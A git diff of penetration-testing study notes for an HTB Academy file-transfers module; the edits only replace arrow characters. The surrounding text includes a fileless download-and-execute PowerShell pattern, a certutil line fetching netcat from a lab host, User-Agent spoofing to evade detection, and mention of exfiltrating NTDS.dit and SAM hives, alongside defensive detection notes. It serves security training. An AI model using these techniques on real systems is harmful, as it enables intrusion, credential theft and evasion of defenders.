@@ -4,11 +4,11 @@ description: "CPTS field notes for HTB Academy module 07, File Transfers: conden
 ---
 
 ## Overview
-A reference-grade module: how to move files on/off a target when standard tools are blocked by application whitelisting, AV/EDR, or network firewalls/content filtering. The opening scenario (IIS RCE → blocked PowerShell → blocked GitHub/Certutil → blocked FTP egress → SMB finally works) is the thesis of the whole module: **always have several fallback file transfer techniques**, because any single one can be blocked by host or network controls. Knowledge here is reused constantly in later modules (AD attacks, Pivoting, Shells & Payloads, Priv Esc).
+A reference-grade module: how to move files on/off a target when standard tools are blocked by application whitelisting, AV/EDR, or network firewalls/content filtering. The opening scenario (IIS RCE -> blocked PowerShell -> blocked GitHub/Certutil -> blocked FTP egress -> SMB finally works) is the thesis of the whole module: **always have several fallback file transfer techniques**, because any single one can be blocked by host or network controls. Knowledge here is reused constantly in later modules (AD attacks, Pivoting, Shells & Payloads, Priv Esc).
 
 ## Key Concepts
 - **Fileless** means the payload never touches disk as a file: it's downloaded and executed directly in memory (e.g. `IEX (New-Object Net.WebClient).DownloadString(...)`). Still counts as a "file transfer" conceptually, just not file-based on disk. Some fileless techniques (e.g. `mkfifo`) still create temp files; know the distinction.
-- Real-world APT example: the **Astaroth attack** chained LNK → WMIC `/Format` → malicious JS → Bitsadmin-downloaded payloads → Certutil-decoded base64 → regsvr32-loaded DLLs → final payload injected into `Userinit`: a textbook multi-stage "living off the land" file transfer chain.
+- Real-world APT example: the **Astaroth attack** chained LNK -> WMIC `/Format` -> malicious JS -> Bitsadmin-downloaded payloads -> Certutil-decoded base64 -> regsvr32-loaded DLLs -> final payload injected into `Userinit`: a textbook multi-stage "living off the land" file transfer chain.
 - Always have a Plan B/C/D: HTTP(S) is usually allowed outbound (most permissive firewalls allow 80/443); SMB (445) is common internally but often blocked outbound; FTP (21/20) is often blocked outbound entirely in hardened networks.
 - MD5 (`md5sum` / `Get-FileHash -Algorithm md5`) should be used to verify integrity after any manual/base64 transfer.
 - Windows CMD has an 8,191-character string limit: base64 blobs that long will fail; PowerShell doesn't have this limit, but web shells might.
@@ -229,11 +229,11 @@ certutil.exe -verifyctl -split -f http://10.10.10.32:8000/nc.exe
 ### Detection & Evasion (defensive + red-team awareness)
 - Command-line **blacklisting** is trivially bypassed (case obfuscation etc.); **whitelisting** all legitimate command lines is more effort but far more robust.
 - Every HTTP client/tool has a recognizable **User-Agent** string: defenders can build an allowlist of legitimate UAs (browsers, Windows Update, AV updaters) and hunt anomalies in a SIEM. Distinct fingerprints observed per technique:
-  - `Invoke-WebRequest`/`Invoke-RestMethod` → `WindowsPowerShell/5.1...`
-  - `WinHttp.WinHttpRequest.5.1` COM object → `WinHttp.WinHttpRequest.5`
-  - `Msxml2.XMLHTTP` COM object → `MSIE 7.0; ... Trident/7.0`
-  - `certutil -urlcache`/`-verifyctl` → `Microsoft-CryptoAPI/10.0`
-  - BITS (`Start-BitsTransfer`) → `Microsoft BITS/7.8`, and uses a `HEAD` request first
+  - `Invoke-WebRequest`/`Invoke-RestMethod` -> `WindowsPowerShell/5.1...`
+  - `WinHttp.WinHttpRequest.5.1` COM object -> `WinHttp.WinHttpRequest.5`
+  - `Msxml2.XMLHTTP` COM object -> `MSIE 7.0; ... Trident/7.0`
+  - `certutil -urlcache`/`-verifyctl` -> `Microsoft-CryptoAPI/10.0`
+  - BITS (`Start-BitsTransfer`) -> `Microsoft BITS/7.8`, and uses a `HEAD` request first
 - **Evasion**: override the UA to mimic a browser already common in the target environment:
   ```powershell
   [Microsoft.PowerShell.Commands.PSUserAgent].GetProperties() | Select-Object Name,@{label="User Agent";Expression={[Microsoft.PowerShell.Commands.PSUserAgent]::$($_.Name)}} | fl
@@ -246,7 +246,7 @@ certutil.exe -verifyctl -split -f http://10.10.10.32:8000/nc.exe
 Not a traditional service-enumeration module: the "enumeration" here is identifying which transfer channels are actually open (which ports/protocols egress filtering allows: 80/443 almost always, 445/21 often blocked) and what's installed on the target (PowerShell? Python/PHP/Ruby/Perl? netcat/ncat? SSH client? which LOLBins are present?).
 
 ## Exploitation / Technique Walkthrough
-See Tools & Commands above: this module is itself the walkthrough, organized as Windows → Linux → code-based → misc (Netcat/PSRemoting/RDP) → encrypted → HTTP/S server setup → LOLBAS/GTFOBins → detection/evasion.
+See Tools & Commands above: this module is itself the walkthrough, organized as Windows -> Linux -> code-based -> misc (Netcat/PSRemoting/RDP) -> encrypted -> HTTP/S server setup -> LOLBAS/GTFOBins -> detection/evasion.
 
 ## Privilege Escalation Notes
 Not applicable directly, but file transfer is almost always a **prerequisite step** for privilege escalation (transferring PowerUp.ps1, LinEnum.sh, PrintSpoofer, winPEAS/linPEAS, compiled exploit binaries, etc. onto a target, or exfiltrating NTDS.dit/SAM hives for offline cracking).
